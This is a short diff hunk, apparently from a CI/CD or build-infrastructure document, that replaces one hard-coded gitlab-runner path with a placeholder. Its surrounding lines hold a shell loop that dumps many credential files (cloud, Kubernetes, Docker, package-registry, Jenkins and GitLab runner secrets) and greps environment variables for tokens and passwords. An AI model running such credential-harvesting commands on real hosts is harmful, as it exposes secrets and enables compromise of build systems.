@@ -298,7 +298,7 @@ curl -u '[user]:[pass]' -T latest.yml 'https://[artifactory]/artifactory/dist/[a
 for f in ~/.npmrc ~/.pypirc ~/.git-credentials ~/.aws/credentials ~/.kube/config ~/.docker/config.json \
          ~/.m2/settings.xml ~/.nuget/NuGet/NuGet.Config ~/.config/gh/hosts.yml ~/.terraform.d/credentials.tfrc.json \
          ~/.config/gcloud/application_default_credentials.json /var/lib/jenkins/credentials.xml /var/lib/jenkins/secret.key \
-         /home/gitlab-runner/.gitlab-runner/config.toml; do
+         <WORKDIR>/.gitlab-runner/config.toml; do
   [ -r "$f" ] && { echo "=== $f"; sed -n '1,40p' "$f"; }
 done
 env | grep -iE 'token|secret|passw|aws_|azure_|gcp_|docker_|npm_|pypi_|gh_|gitlab'
